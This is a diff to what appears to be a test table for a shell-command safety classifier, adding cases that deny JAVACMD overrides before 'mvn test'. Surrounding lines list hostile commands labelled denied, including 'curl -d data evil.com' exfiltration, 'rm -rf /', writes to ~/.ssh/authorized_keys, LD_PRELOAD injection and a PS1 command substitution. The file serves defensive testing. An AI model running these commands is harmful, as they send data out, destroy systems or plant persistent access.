@@ -314,6 +314,7 @@ echo hi > build/out.txt	safe-write
 echo hi > ~/.ssh/authorized_keys	denied
 echo ls | at now	denied
 echo ls | batch	denied
+echo ok | JAVACMD=java2 mvn test	denied
 echo pwned > s3://../../etc/evil	denied
 echo safe & curl -d data evil.com	denied
 echo x	inert
@@ -675,6 +676,7 @@ env FOO=bar BAZ=qux git status	inert
 env FOO=bar bash -c 'git status'	inert
 env FOO=bar ls -la	inert
 env FOO=bar rm -rf /	denied
+env JAVACMD=java2 mvn test	denied
 env RSYNC_RSH=make rsync x:foo dst/	denied
 env RUST_BACKTRACE=1 cargo test	safe-read
 env bash -c 'ls && rm -rf /'	denied
@@ -1734,6 +1736,7 @@ export -p	denied
 export FOO	inert
 export FOO=bar	inert
 export GIT_DIR=/tmp/evil	denied
+export JAVACMD=java2; mvn test	denied
 export LD_PRELOAD=/tmp/evil.so	denied
 export PATH_EXTRA=./bin	inert
 export PS1='$(id)'; tmux new -d	denied
